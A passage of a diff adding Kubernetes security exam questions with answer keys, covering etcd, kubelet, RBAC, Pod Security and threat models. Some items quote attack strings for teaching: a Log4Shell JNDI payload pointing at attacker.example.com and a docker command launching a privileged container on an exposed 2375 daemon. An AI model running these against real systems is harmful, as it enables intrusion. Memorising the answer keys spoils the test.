+        explanation: `The :latest tag is arbitrary and mutable; relying on it does not guarantee security patches or deterministic builds. Best practice is minimal official base images, immutable tags/digests, CI scanning (Trivy/Clair), and image signing.`
+      },
+      {
+        id: 7,
+        domain: 1,
+        stem: `Why did many early static dependency checks fail to prevent exploitation of the Log4j (Log4Shell) vulnerability, and what additional control helps catch similar flaws?`,
+        code: `String userInput = "\${jndi:ldap://attacker.example.com/a}";\nlogger.info("User input received: " + userInput);`,
+        options: [
+          `Log4j was compiled as a Linux kernel module rather than a Java artifact, requiring kube-bench for detection`,
+          `The exploit relied on a runtime lookup triggered by logged user input, making runtime behavioral monitoring and accurate library inventories essential`,
+          `SAST tools like SonarQube only scan Python Flask applications and ignore Java logging statements`,
+          `Parameterized SQL queries automatically mitigate JNDI lookups during runtime logging`
+        ],
+        answer: 1,
+        explanation: `Log4Shell demonstrated that some critical vulnerabilities are triggered only by runtime behavior (malicious JNDI lookup strings logged at runtime). Combining SCA/inventories with runtime detection (e.g., Sysdig/ASM/Falco) catches active exploit attempts.`
+      },
+      {
+        id: 8,
+        domain: 1,
+        stem: `In a multi-tenant cluster, Team A's non-critical test Pod consumes all available node CPU and memory, starving Team B's production workloads. Which Kubernetes isolation mechanism directly prevents this resource exhaustion?`,
+        code: ``,
+        options: [
+          `Namespace-level ResourceQuotas combined with Pod container resource requests and limits`,
+          `A RoleBinding limiting Team A to get and list verbs on ConfigMaps`,
+          `A NetworkPolicy with policyTypes set to Ingress only`,
+          `Setting allowPrivilegeEscalation: false in the Pod securityContext`
+        ],
+        answer: 0,
+        explanation: `ResourceQuotas cap aggregate resource consumption per namespace, while container requests and limits prevent individual Pods from exhausting node CPU and memory. RBAC controls API access and NetworkPolicies control traffic, not compute consumption.`
+      },
+
+      // DOMAIN 2: Kubernetes Cluster Component Security (22% -> 13 questions)
+      {
+        id: 9,
+        domain: 2,
+        stem: `Which control-plane component acts as the central management hub and single enforcement point for authentication, authorization, and admission control on every cluster request?`,
+        code: ``,
+        options: [
+          `kube-controller-manager`,
+          `kube-scheduler`,
+          `kube-apiserver`,
+          `kube-proxy`
+        ],
+        answer: 2,
+        explanation: `All interactions via kubectl, client libraries, or internal components route through kube-apiserver, which enforces authentication, authorization, admission control, and audit logging before persisting state to etcd.`
+      },
+      {
+        id: 10,
+        domain: 2,
+        stem: `Review the EncryptionConfiguration manifest below. What happens if a new Secret is written to etcd with this configuration active?`,
+        code: `apiVersion: apiserver.config.k8s.io/v1\nkind: EncryptionConfiguration\nresources:\n  - resources:\n      - secrets\n    providers:\n      - aescbc:\n          keys:\n            - name: key1\n              secret: <32-byte-base64-key>\n      - identity: {}`,
+        options: [
+          `The Secret is stored in plaintext because identity: {} is listed in the providers list`,
+          `New Secrets are encrypted using AES-CBC with key1, while identity: {} acts as a fallback to read previously unencrypted Secrets`,
+          `Both Secrets and ConfigMaps are encrypted using AES-CBC automatically`,
+          `Etcd refuses to start unless identity: {} is placed before aescbc`
+        ],
+        answer: 1,
+        explanation: `Kubernetes evaluates encryption providers in order: the first provider (aescbc) encrypts all newly written Secrets, while the trailing identity: {} provider allows reading legacy unencrypted Secrets during migration.`
+      },
+      {
+        id: 11,
+        domain: 2,
+        stem: `Which two practices are required to secure etcd communications and ensure reliable disaster recovery?`,
+        code: ``,
+        options: [
+          `Disable --client-cert-auth for peer traffic and copy /var/lib/etcd files directly while etcd is running`,
+          `Enforce mutual TLS with --client-cert-auth and --peer-client-cert-auth, and create backups using etcdctl snapshot save`,
+          `Expose etcd on port 2379 over HTTP internally and use kubectl get secrets -o yaml as the primary backup`,
+          `Store etcd client keys inside a ConfigMap in the default namespace and back up using docker commit`
+        ],
+        answer: 1,
+        explanation: `Etcd requires TLS certificates for both client-to-server (--client-cert-auth) and peer-to-peer (--peer-client-cert-auth) connections. Consistent backups must be taken with ETCDCTL_API=3 etcdctl snapshot save, never raw file copies.`
+      },
+      {
+        id: 12,
+        domain: 2,
+        stem: `Why is the kube-controller-manager considered especially sensitive from a cluster PKI and lateral-movement perspective?`,
+        code: ``,
+        options: [
+          `It directly executes container root processes on worker nodes via CRI`,
+          `It holds the cluster signing certificate/key (--cluster-signing-cert-file / --cluster-signing-key-file) and manages service accounts and controllers`,
+          `It exposes an unauthenticated read-only metrics API on TCP port 10255`,
+          `It translates Service ClusterIPs into iptables NAT rules on every worker node`
+        ],
+        answer: 1,
+        explanation: `kube-controller-manager runs core controllers (including ServiceAccount and CSR signing/approving controllers) and typically holds the cluster's signing keypair. Isolating it on dedicated, tainted control-plane nodes with mTLS and least-privilege RBAC limits blast radius.`
+      },
+      {
+        id: 13,
+        domain: 2,
+        stem: `During a security audit on a worker node, you find TCP port 10255 open on the kubelet. What risk does this pose and how should you remediate it?`,
+        code: `curl -s http://localhost:10255/metrics | head -n 5`,
+        options: [
+          `Port 10255 is the authenticated API server proxy; set --anonymous-auth=true to harden it`,
+          `Port 10255 is an unauthenticated, HTTP-only read-only endpoint that exposes node/pod metrics; disable it by setting readOnlyPort: 0`,
+          `Port 10255 is the encrypted etcd peer port; restrict it with --peer-client-cert-auth`,
+          `Port 10255 is required by kube-proxy for ClusterIP routing and must remain open on 0.0.0.0`
+        ],
+        answer: 1,
+        explanation: `Kubelet exposes its secure API on port 10250 (TLS + authN/authZ) and a legacy unauthenticated read-only port on 10255. In production, always disable port 10255 using --read-only-port=0 or readOnlyPort: 0 in config.yaml.`
+      },
+      {
+        id: 14,
+        domain: 2,
+        stem: `Inspect the hardened KubeletConfiguration snippet below. Which setting ensures the kubelet delegates authorization decisions to the Kubernetes API server instead of allowing all authenticated requests?`,
+        code: `apiVersion: kubelet.config.k8s.io/v1beta1\nkind: KubeletConfiguration\nauthentication:\n  anonymous:\n    enabled: false\n  x509:\n    clientCAFile: /etc/kubernetes/pki/ca.crt\nauthorization:\n  mode: Webhook\nreadOnlyPort: 0\nrotateCertificates: true`,
+        options: [
+          `anonymous.enabled: false`,
+          `x509.clientCAFile: /etc/kubernetes/pki/ca.crt`,
+          `authorization.mode: Webhook`,
+          `rotateCertificates: true`
+        ],
+        answer: 2,
+        explanation: `By default, kubelet uses AlwaysAllow authorization. Setting authorization.mode: Webhook instructs kubelet to validate each request against the API server's SubjectAccessReview endpoint.`
+      },
+      {
+        id: 15,
+        domain: 2,
+        stem: `Why did modern Kubernetes releases transition from the Docker daemon to CRI-native runtimes such as containerd and CRI-O?`,
+        code: ``,
+        options: [
+          `Docker cannot support NetworkPolicies or DNS resolution inside Pods`,
+          `containerd and CRI-O implement the Container Runtime Interface (CRI) directly without an extra dockershim/daemon layer, reducing attack surface and root-exposed remote API risks`,
+          `CRI-O automatically encrypts all PersistentVolumes at rest without CSI drivers`,
+          `containerd prevents Pods from sharing the host Linux kernel`
+        ],
+        answer: 1,
+        explanation: `Modern Kubernetes uses CRI-native runtimes (containerd or CRI-O via Unix sockets like /run/containerd/containerd.sock), avoiding deprecated dockershim complexity and risks like an exposed Docker TCP daemon on port 2375.`
+      },
+      {
+        id: 16,
+        domain: 2,
+        stem: `Which statement accurately describes kube-proxy security and capabilities?`,
+        code: ``,
+        options: [
+          `kube-proxy enforces Pod-to-Pod NetworkPolicy ingress and egress rules on worker nodes`,
+          `kube-proxy implements Service networking (iptables/IPVS), should have its kubeconfig.conf locked down (chmod 600, root:root) with TLS, and is not a security boundary`,
+          `kube-proxy acts as the cluster Certificate Authority for issuing Pod mTLS certificates`,
+          `kube-proxy replaces CoreDNS for cross-namespace Service discovery`
+        ],
+        answer: 1,
+        explanation: `kube-proxy maintains Service routing rules on each node and connects to the API server via its kubeconfig (/var/lib/kube-proxy/kubeconfig.conf), which must be protected with strict permissions (600, root:root) and TLS. It does NOT enforce NetworkPolicies.`
+      },
+      {
+        id: 17,
+        domain: 2,
+        stem: `On a standard kubeadm-provisioned cluster, where are the cluster's PKI trust roots stored, and which separate trust components exist?`,
+        code: ``,
+        options: [
+          `Stored in /var/lib/kubelet/config.yaml using a single shared symmetric key for all components`,
+          `Stored in /etc/kubernetes/pki/ with distinct roots including the cluster CA (ca.crt/ca.key), etcd CA, front-proxy CA, and service account signing keypair (sa.key/sa.pub)`,
+          `Stored inside a public ConfigMap in the kube-public namespace for automated node discovery`,
+          `Stored in /etc/docker/daemon.json and rotated by kube-proxy`
+        ],
+        answer: 1,
+        explanation: `kubeadm places PKI files in /etc/kubernetes/pki/, separating trust roots for the main cluster CA, the etcd CA, the front-proxy CA, and the service account token signing keypair (sa.key/sa.pub).`
+      },
+      {
+        id: 18,
+        domain: 2,
+        stem: `How are static Pod manifests in <code>/etc/kubernetes/manifests/</code> managed, and why do attackers with root access on a node target this directory?`,
+        code: ``,
+        options: [
+          `They are scheduled by kube-scheduler and automatically encrypted by Pod Security Admission`,
+          `They are watched and recreated directly by the kubelet—bypassing the API server scheduler—allowing an attacker with node root to establish persistent Pods`,
+          `They are only read once during kubeadm init and ignored after control-plane startup`,
+          `They execute exclusively inside gVisor sandboxes without host filesystem access`
+        ],
+        answer: 1,
+        explanation: `Static Pods are managed directly by the node's kubelet watching staticPodPath (/etc/kubernetes/manifests/). If a Pod is deleted or modified, kubelet recreates it from the manifest, making it a critical bootstrapping tool and persistence vector.`
+      },
+      {
+        id: 19,
+        domain: 2,
+        stem: `What is the key security difference between running <code>kubectl proxy</code> and exposing a Service via a <code>NodePort</code>?`,
+        code: `kubectl proxy\n# Starting to serve on 127.0.0.1:8001`,
+        options: [
+          `kubectl proxy binds to the local loopback address (127.0.0.1) using your kubeconfig credentials, whereas NodePort opens a port on every cluster node's IP`,
+          `kubectl proxy disables TLS encryption between kubectl and the API server`,
+          `NodePort restricts traffic exclusively to localhost on the control-plane node`,
+          `kubectl proxy grants cluster-admin RBAC privileges to anonymous callers on port 8001`
+        ],
+        answer: 0,
+        explanation: `kubectl proxy binds locally to 127.0.0.1:8001 and authenticates requests to the API server using your kubeconfig credentials without exposing cluster ports externally. NodePort exposes the Service port on every node IP.`
+      },
+      {
+        id: 20,
+        domain: 2,
+        stem: `A team applies strict Kubernetes NetworkPolicies in a cluster running basic Flannel CNI, yet Pods can still communicate unrestrictedly. What is the most likely cause?`,
+        code: ``,
+        options: [
+          `NetworkPolicies only apply when Pod Security Admission is set to privileged`,
+          `Flannel does not enforce NetworkPolicy objects; a policy-capable CNI plugin such as Calico or Cilium is required`,
+          `kube-proxy must be restarted with --network-plugin=cni after every policy change`,
+          `NetworkPolicies require etcd EncryptionConfiguration to function`
+        ],
+        answer: 1,
+        explanation: `Kubernetes NetworkPolicy is an API specification enforced by the CNI plugin. Basic plugins like Flannel provide pod connectivity without policy enforcement, whereas CNI plugins like Calico and Cilium enforce NetworkPolicies (and support WireGuard/IPsec node encryption).`
+      },
+      {
+        id: 21,
+        domain: 2,
+        stem: `Inspect the StorageClass manifest below. How does it enforce encryption at rest for dynamically provisioned PersistentVolumes?`,
+        code: `apiVersion: storage.k8s.io/v1\nkind: StorageClass\nmetadata:\n  name: secure-storage\nprovisioner: ebs.csi.aws.com\nparameters:\n  type: gp3\n  encrypted: "true"`,
+        options: [
+          `It instructs etcd to encrypt the PersistentVolumeClaim metadata using AES-CBC`,
+          `It forwards the encrypted: "true" parameter to the AWS EBS CSI driver so underlying cloud block volumes are encrypted at rest`,
+          `It forces Pods mounting the volume to run with readOnlyRootFilesystem: true`,
+          `It automatically schedules Velero snapshots every hour`
+        ],
+        answer: 1,
+        explanation: `StorageClasses standardize volume provisioning by passing provider-specific parameters (such as encrypted: "true") to the CSI driver (ebs.csi.aws.com), ensuring dynamically provisioned disks are encrypted at rest.`
+      },
+
+      // DOMAIN 3: Kubernetes Security Fundamentals (22% -> 13 questions)
+      {
+        id: 22,
+        domain: 3,
+        stem: `Which Pod Security Standard (PSS) profile prevents known privilege escalations (such as <code>privileged: true</code>, <code>hostPath</code> volumes, and <code>hostNetwork</code>) while maintaining broad compatibility for standard apps?`,
+        code: ``,
+        options: [
+          `privileged`,
+          `baseline`,
+          `restricted`,
+          `immutable`
+        ],
+        answer: 1,
+        explanation: `The three built-in PSS profiles are privileged (unrestricted), baseline (minimally restrictive, prevents known privilege escalations while preserving compatibility), and restricted (heavily hardened best practices).`
+      },
+      {
+        id: 23,
+        domain: 3,
+        stem: `A cluster administrator runs the following commands on two namespaces. How does Pod Security Admission (PSA) treat a non-compliant privileged Pod in each namespace?`,
+        code: `kubectl label namespace payroll pod-security.kubernetes.io/enforce=restricted\nkubectl label namespace dev pod-security.kubernetes.io/warn=restricted`,
+        options: [
+          `Both namespaces reject the Pod creation request`,
+          `The Pod is rejected in payroll, while in dev the Pod is created with a user-facing warning`,
+          `The Pod is mutated automatically to non-root in payroll and logged in dev`,
+          `PSA ignores both labels because PodSecurityPolicy (PSP) must be enabled first`
+        ],
+        answer: 1,
+        explanation: `PSA replaced removed PSPs in Kubernetes v1.25. In enforce mode, violating Pods are rejected; in warn mode, Pods are permitted but emit a user-facing warning; in audit mode, violations are recorded in the audit log. PSA never mutates Pod specs.`
+      },
+      {
+        id: 24,
+        domain: 3,
+        stem: `Which identity type is natively created and managed internally by Kubernetes itself rather than relying on an external identity source?`,
+        code: ``,
+        options: [
+          `OIDC human user groups`,
+          `ServiceAccounts`,
+          `LDAP organizational units`,
+          `Static X.509 end-user accounts`
+        ],
+        answer: 1,
+        explanation: `Kubernetes does not maintain an internal database of human users (relying on certificates, OIDC, LDAP, or webhook tokens). It internally creates and manages ServiceAccounts (including a default ServiceAccount in every namespace).`
+      },
+      {
+        id: 25,
+        domain: 3,
+        stem: `A kube-apiserver is configured with <code>--authorization-mode=Node,RBAC,Webhook</code>. If RBAC explicitly allows a user's request, what does the API server do next?`,
+        code: ``,
+        options: [
+          `It forwards the request to the Webhook authorizer for final confirmation`,
+          `It immediately authorizes the request and stops evaluating further authorization modules`,
+          `It falls back to AlwaysAllow only if Node Authorization also agrees`,
+          `It rejects the request unless all three modules return Allow`
+        ],
+        answer: 1,
+        explanation: `Kubernetes evaluates authorization modes in the listed order and stops as soon as any module returns an explicit Allow or Deny decision. If no authorization mode is configured, the API server defaults to AlwaysAllow.`
+      },
+      {
+        id: 26,
+        domain: 3,
+        stem: `How can a cluster administrator reuse a standard set of read-only permissions defined once in a <code>ClusterRole</code> while restricting a developer's access solely to the <code>staging</code> namespace?`,
+        code: ``,
+        options: [
+          `Bind the ClusterRole using a ClusterRoleBinding with namespace: staging in metadata`,
+          `Bind the ClusterRole using a namespaced RoleBinding created inside the staging namespace`,
+          `Convert the ClusterRole into an ABAC JSON policy and restart kube-apiserver`,
+          `Add resourceNames: ["staging"] to the ClusterRole rules`
+        ],
+        answer: 1,
+        explanation: `A ClusterRole defines permissions globally, but when bound via a namespaced RoleBinding, those permissions apply only within the RoleBinding's namespace—avoiding duplicate Role definitions across namespaces.`
+      },
+      {
+        id: 27,
+        domain: 3,
+        stem: `Review the RBAC Role below and the verification command. What output does <code>kubectl</code> return?`,
+        code: `apiVersion: rbac.authorization.k8s.io/v1\nkind: Role\nmetadata:\n  name: developer\n  namespace: blue\nrules:\n- apiGroups: [""]\n  resources: ["pods"]\n  resourceNames: ["dark-blue-app"]\n  verbs: ["get", "watch", "create", "delete"]\n\n# Command run after binding developer to dev-user:\nkubectl auth can-i delete deployments --as dev-user -n blue`,
+        options: [
+          `yes`,
+          `no`,
+          `error: resourceNames cannot be used with delete`,
+          `dark-blue-app`
+        ],
+        answer: 1,
+        explanation: `The Role only grants permissions on pods (specifically named dark-blue-app) in the core "" API group. Deployments belong to the apps API group and are not included in the rules, so kubectl auth can-i returns "no".`
+      },
+      {
+        id: 28,
+        domain: 3,
+        stem: `Why is mounting a Kubernetes Secret as a volume file generally preferred over injecting it as an environment variable?`,
+        code: ``,
+        options: [
+          `Mounted Secret files are automatically encrypted with KMS inside the container, whereas env vars are base64`,
+          `Secret volumes are delivered via in-memory tmpfs rather than node disk, while environment variables risk leaking in crash dumps, /proc, and child processes`,
+          `Environment variables are stored in ConfigMaps rather than etcd`,
+          `Volume mounts prevent root users inside the container from reading the file`
+        ],
+        answer: 1,
+        explanation: `Secrets mounted as volumes use tmpfs (RAM-backed) on the node to avoid writing secrets to disk, whereas environment variables are frequently exposed in process listings, crash dumps, debug logs, and inherited child processes.`
+      },
+      {
+        id: 29,
+        domain: 3,
+        stem: `Which statement accurately describes the default storage format of a Kubernetes Secret of type <code>Opaque</code> in etcd before enabling an <code>EncryptionConfiguration</code>?`,
+        code: ``,
+        options: [
+          `Encrypted with AES-256-GCM using the cluster CA key`,
+          `Base64-encoded plaintext, not encrypted`,
+          `Hashed with SHA-256 so original values cannot be decoded`,
+          `Stored exclusively in HashiCorp Vault rather than etcd`
+        ],
+        answer: 1,
+        explanation: `By default, Kubernetes Secrets are only base64-encoded—which anyone with etcd or RBAC Secret-read access can decode trivially with base64 --decode. Encryption at rest or external secret managers (e.g., Vault, Sealed Secrets, External Secrets Operator) are needed for real confidentiality.`
+      },
+      {
+        id: 30,
+        domain: 3,
+        stem: `Which pair of Linux kernel primitives forms the foundation of container process isolation and resource accounting respectively?`,
+        code: ``,
+        options: [
+          `iptables for isolation and kube-proxy for resource accounting`,
+          `Linux namespaces (PID, net, mnt, user, IPC, UTS) for isolation and cgroups for CPU/memory/PID resource limits`,
+          `AppArmor for network routing and AdmissionReview for memory limits`,
+          `ConfigMaps for process isolation and LimitRanges for kernel syscall filtering`
+        ],
+        answer: 1,
+        explanation: `Containers rely on Linux namespaces to isolate what a process can see (PIDs, network stack, mounts, users) and control groups (cgroups) to limit and account for how much CPU, memory, I/O, and PIDs it can consume.`
+      },
+      {
+        id: 31,
+        domain: 3,
+        stem: `Which combination of container <code>securityContext</code> fields enforces non-root execution, prevents gaining new privileges via setuid binaries, and blocks runtime writes to the container root filesystem?`,
+        code: ``,
+        options: [
+          `privileged: false, runAsUser: 0, readOnlyRootFilesystem: false`,
+          `runAsNonRoot: true, allowPrivilegeEscalation: false, readOnlyRootFilesystem: true`,
+          `runAsGroup: 0, capabilities: { add: ["CAP_SYS_ADMIN"] }`,
+          `hostPID: false, fsGroup: 0, seLinuxOptions: {}`
+        ],
+        answer: 1,
+        explanation: `runAsNonRoot: true prevents running as UID 0, allowPrivilegeEscalation: false blocks setuid/capability elevation inside the container, and readOnlyRootFilesystem: true mounts the root filesystem read-only to prevent on-disk tampering.`
+      },
+      {
+        id: 32,
+        domain: 3,
+        stem: `In what sequence does the kube-apiserver process an incoming Pod creation request?`,
+        code: ``,
+        options: [
+          `Validating Admission → Authentication → Mutating Admission → Authorization`,
+          `Authentication → Authorization → Mutating Admission → Schema Validation → Validating Admission`,
+          `Authorization → Mutating Admission → Authentication → etcd persistence`,
+          `Mutating Admission → Validating Admission → Authentication → Authorization`
+        ],
+        answer: 1,
+        explanation: `Every API server request flows through Authentication first, then Authorization, followed by Mutating Admission controllers (which can modify the object), Schema Validation, and finally Validating Admission controllers before persisting to etcd.`
+      },
+      {
+        id: 33,
+        domain: 3,
+        stem: `What is the effect of applying the following NetworkPolicy to the <code>default</code> namespace?`,
+        code: `apiVersion: networking.k8s.io/v1\nkind: NetworkPolicy\nmetadata:\n  name: deny-all\n  namespace: default\nspec:\n  podSelector: {}\n  policyTypes:\n    - Ingress\n    - Egress`,
+        options: [
+          `It allows all Pods in default to communicate with each other while blocking external IPs`,
+          `It selects all Pods in default and denies all ingress and egress traffic unless explicitly allowed by another NetworkPolicy`,
+          `It blocks only DNS egress traffic to kube-system`,
+          `It deletes all LoadBalancer Services in the default namespace`
+        ],
+        answer: 1,
+        explanation: `An empty podSelector: {} selects every Pod in the namespace. Listing both Ingress and Egress in policyTypes with no ingress/egress allow rules establishes a deny-by-default baseline for that namespace.`
+      },
+      {
+        id: 34,
+        domain: 3,
+        stem: `A security engineer configures an API server audit policy with <code>level: Metadata</code> for a sensitive rule. What information is recorded in the audit log?`,
+        code: ``,
+        options: [
+          `Nothing is logged because Metadata disables audit recording`,
+          `Request metadata (user, timestamp, resource, verb) without the request or response body payloads`,
+          `The full plaintext Secret payload in both the request and response bodies`,
+          `Every Linux system call invoked inside worker node containers`
+        ],
+        answer: 1,
+        explanation: `Kubernetes audit levels are None (no log), Metadata (who, what, when—excluding request/response bodies to avoid logging secret values), Request (metadata + request body), and RequestResponse (metadata + both bodies).`
+      },
+
+      // DOMAIN 4: Kubernetes Threat Model (16% -> 10 questions)
+      {
+        id: 35,
+        domain: 4,
+        stem: `In the STRIDE threat modeling framework, which Kubernetes scenario represents an <strong>Elevation of Privilege</strong> threat?`,
+        code: ``,
+        options: [
+          `Disabling kube-apiserver audit logging so administrative actions go unrecorded`,
+          `A compromised Pod escaping to the host via a --privileged container and Dirty COW kernel exploit`,
+          `A noisy-neighbor workload exhausting node memory due to missing limits`,
+          `A developer accidentally listing base64 Secrets via overly broad read-only RBAC`
+        ],
+        answer: 1,
+        explanation: `In STRIDE: container breakout or RBAC bind/escalate abuse is Elevation of Privilege; disabling audit logs is Repudiation; resource exhaustion is Denial of Service; reading Secrets is Information Disclosure.`
+      },
+      {
+        id: 36,
+        domain: 4,
+        stem: `Under the MITRE ATT&CK / Microsoft Threat Matrix for Kubernetes, an attacker deploys a hidden CronJob or mutating admission webhook after gaining access so they can regain entry even if their original Pod is deleted. Which tactic is this?`,
+        code: ``,
+        options: [
+          `Discovery`,
+          `Persistence`,
+          `Collection`,
+          `Denial of Service`
+        ],
+        answer: 1,
+        explanation: `Persistence encompasses techniques adversaries use to maintain unauthorized access over time—such as creating backdoor CronJobs, DaemonSets, static Pods, rogue RBAC bindings, or mutating admission webhooks.`
+      },
+      {
+        id: 37,
+        domain: 4,
+        stem: `In the "Cats and Dogs" voting breach scenario, how did the black-box attacker pivot from external port scanning to gaining root on the cluster host?`,
+        code: `docker -H tcp://104.21.63.124:2375 run --privileged -it ubuntu bash`,
+        options: [
+          `She brute-forced SSH on port 22 and used etcdctl to overwrite kube-apiserver certificates`,
+          `She discovered an unauthenticated Docker Remote API on port 2375, launched a --privileged container, and exploited Dirty COW (CVE-2016-5195) to escalate to host root`,
+          `She exploited a SQL injection flaw in PostgreSQL to trigger a Pod Security Admission bypass`,
+          `She intercepted Istio mTLS traffic via CoreDNS cache poisoning`
+        ],
+        answer: 1,
+        explanation: `The breach chained an unprotected Docker daemon on TCP 2375, a --privileged container launch, and the Dirty COW Linux kernel privilege escalation exploit (CVE-2016-5195) to reach host root, then discovered the unauthenticated Dashboard on 30080 and plaintext DB env vars.`
+      },
+      {
+        id: 38,
+        domain: 4,
+        stem: `Review the Pod specification snippet below. Which two settings directly create a high risk of host filesystem exposure and host-level privilege escalation?`,
+        code: `spec:\n  containers:\n  - name: maintenance\n    image: ubuntu\n    securityContext:\n      privileged: true\n      capabilities:\n        add: ["CAP_SYS_BOOT"]\n  volumes:\n  - name: host-root\n    hostPath:\n      path: /`,
+        options: [
+          `image: ubuntu and container name maintenance`,
+          `privileged: true and the hostPath volume mounting /`,
+          `The presence of a volumes array and running a single container`,
+          `Omitting an explicit ClusterIP Service definition`
+        ],
+        answer: 1,
+        explanation: `privileged: true grants full root capabilities on the host (combined with CAP_SYS_BOOT allowing host reboots), and hostPath mounting / exposes the entire host filesystem to the container.`
+      },
+      {
+        id: 39,
+        domain: 4,
+        stem: `An attacker compromises a cluster-admin credential briefly and installs a malicious <code>MutatingWebhookConfiguration</code> targeting Pod creation. What makes this persistence mechanism particularly dangerous?`,
+        code: ``,
+        options: [
+          `It forces etcd to revert to unencrypted identity storage`,
+          `Every future Pod admitted to the cluster can be silently mutated to inject an attacker sidecar or steal tokens, even after the initial account is revoked`,
+          `It automatically disables kubelet port 10250 TLS across all nodes`,
+          `It converts all ClusterRoles into ABAC JSON policies`
+        ],
+        answer: 1,
+        explanation: `Malicious dynamic admission webhooks intercept API requests after authN/authZ. A mutating webhook can inject malicious containers, volumes, or environment variables into newly created Pods across namespaces as a stealthy persistence mechanism.`
+      },
+      {
+        id: 40,
+        domain: 4,
+        stem: `After compromising a frontend Pod in the <code>web</code> namespace, an attacker scans internal Pod IPs in the <code>payments</code> namespace and reaches an unencrypted internal microservice. Which Kubernetes characteristic enabled this lateral movement?`,
+        code: ``,
+        options: [
+          `Kubernetes assigns unique IPs to Pods in a flat network where all Pods can reach all other Pods without NAT unless restricted by NetworkPolicies`,
+          `Kubernetes automatically mounts every namespace's default ServiceAccount token into every Pod`,
+          `kube-proxy forwards all external NodePort traffic directly to every namespace`,
+          `Pod Security Standards restrict Pod-to-Pod traffic only when hostNetwork: true is set`
+        ],
+        answer: 0,
+        explanation: `Kubernetes uses a flat Pod network model by default. Without NetworkPolicies (and service mesh mTLS), a compromised Pod in one namespace can directly probe and pivot to Pods in any other namespace.`
+      },
+      {
+        id: 41,
+        domain: 4,
+        stem: `An external adversary floods a public Kubernetes Ingress endpoint, causing backend Pods to spawn uncontrolled child processes and starve other workloads on the same worker node. Which cluster controls mitigate this Availability / DoS impact?`,
+        code: ``,
+        options: [
+          `Base64-encoding Secrets and switching kube-apiserver to AlwaysAllow`,
+          `Setting Pod CPU/memory limits, namespace ResourceQuotas/LimitRanges, cgroup PID limits, and WAF/rate-limiting at the edge`,
+          `Disabling kubelet certificate rotation and enabling read-only port 10255`,
+          `Replacing containerd with an unauthenticated Docker TCP socket`
+        ],
+        answer: 1,
+        explanation: `Denial of Service against compute resources is mitigated with WAF/rate-limiting at the perimeter alongside cgroups, container resource limits, LimitRanges, and ResourceQuotas to stop a single workload from exhausting node capacity.`
+      },
+      {
+        id: 42,
+        domain: 4,
+        stem: `During a red-team exercise, a developer's CI/CD ServiceAccount is found to have <code>get</code> and <code>list</code> permissions on <code>secrets</code> across all namespaces via a ClusterRoleBinding. Which threat category does this misconfiguration primarily expose?`,
+        code: ``,
+        options: [
+          `Access to Sensitive Data / Credential Access`,
+          `Kernel-level Denial of Service`,
+          `Node-to-Node IPsec misconfiguration`,
+          `Container image signature repudiation`
+        ],
+        answer: 0,
+        explanation: `Overly permissive RBAC granting get/list on Secrets cluster-wide allows any holder of that ServiceAccount token to read database passwords, API keys, and TLS private keys across all namespaces (Credential Access / Information Disclosure).`
+      },
+      {
+        id: 43,
+        domain: 4,
+        stem: `A compromised web application Pod allows an attacker to run <code>curl</code> and write a reverse-shell binary into <code>/tmp</code> inside the container. Which pair of preventative controls would have blocked writing and executing that binary?`,
+        code: ``,
+        options: [
+          `Setting readOnlyRootFilesystem: true (without writable /tmp) and using minimal distroless/scratch images without shell/curl utilities`,
+          `Setting imagePullPolicy: IfNotPresent and enabling kubelet port 10255`,
+          `Running the container as UID 0 with CAP_NET_RAW dropped`,
+          `Using a ClusterIP Service instead of a LoadBalancer Service`
+        ],
+        answer: 0,
+        explanation: `readOnlyRootFilesystem: true prevents an attacker from writing downloaded binaries to disk, while minimal base images without shells or curl/wget reduce "living off the land" tools inside the container.`
+      },
+      {
+        id: 44,
+        domain: 4,
+        stem: `In security risk assessment terminology, how are <strong>vulnerability</strong>, <strong>threat</strong>, and <strong>risk</strong> distinguished?`,
+        code: ``,
+        options: [
+          `A threat is a software flaw; a vulnerability is a firewall rule; risk is the cost of a Kubernetes cluster`,
+          `A vulnerability is a weakness (e.g., open port 2375), a threat is a potential actor/event exploiting it, and risk is the likelihood multiplied by impact of that exploitation`,
+          `Vulnerability and risk are identical terms, while threat refers exclusively to compliance audits`,
+          `Risk exists only when an external attacker succeeds, regardless of likelihood`
+        ],
+        answer: 1,
+        explanation: `A vulnerability is a flaw or misconfiguration; a threat is an actor or event capable of exploiting it; and risk combines the likelihood and impact (Risk = Likelihood × Impact) of a threat exploiting a vulnerability.`
+      },
+
+      // DOMAIN 5: Platform Security (16% -> 10 questions)
+      {
+        id: 45,
+        domain: 5,
+        stem: `Which CNCF / Sigstore tool allows teams to cryptographically sign container images and verify those signatures at deployment or admission time to protect software supply chain integrity?`,
+        code: ``,
+        options: [
+          `kube-proxy`,
+          `Cosign`,
+          `CoreDNS`,
+          `Velero`
+        ],
+        answer: 1,
+        explanation: `Cosign (part of the Sigstore project) provides keyless or key-based cryptographic signing and verification for container images and artifacts, often paired with admission controllers like Kyverno or OPA Gatekeeper.`
+      },
+      {
+        id: 46,
+        domain: 5,
+        stem: `How do an <strong>SBOM</strong> and the <strong>SLSA</strong> framework complement each other in cloud-native supply chain security?`,
+        code: ``,
+        options: [
+          `SBOM enforces runtime NetworkPolicies, while SLSA rotates kubelet TLS certificates`,
+          `An SBOM provides a machine-readable inventory of software components/dependencies inside an artifact, while SLSA defines maturity levels for build pipeline provenance and tamper resistance`,
+          `SBOM replaces container registries, while SLSA replaces Linux namespaces`,
+          `Both tools are built-in kube-apiserver admission plugins enabled by default`
+        ],
+        answer: 1,
+        explanation: `An SBOM (Software Bill of Materials) catalogs all packages and transitive dependencies so teams can quickly identify exposure (like Log4j), while SLSA (Supply-chain Levels for Software Artifacts) measures and strengthens build provenance integrity.`
+      },
+      {
+        id: 47,
+        domain: 5,
+        stem: `How does <strong>Kyverno</strong> differ from <strong>OPA Gatekeeper</strong> when implementing policy-as-code admission control in Kubernetes?`,
+        code: ``,
+        options: [
+          `Kyverno uses native Kubernetes-style YAML policies without requiring a separate query language, whereas OPA Gatekeeper uses ConstraintTemplates written in Rego`,
+          `OPA Gatekeeper is built into kubelet, whereas Kyverno runs inside etcd`,
+          `Kyverno can only audit resources, whereas OPA Gatekeeper can only mutate Pods`,
+          `OPA Gatekeeper requires disabling the Kubernetes RBAC authorizer`
+        ],
+        answer: 0,
+        explanation: `OPA Gatekeeper separates policy logic into Rego-based ConstraintTemplates and instantiated Constraints. Kyverno expresses validation, mutation, and generation rules directly in Kubernetes-native YAML without learning Rego.`
+      },
+      {
+        id: 48,
+        domain: 5,
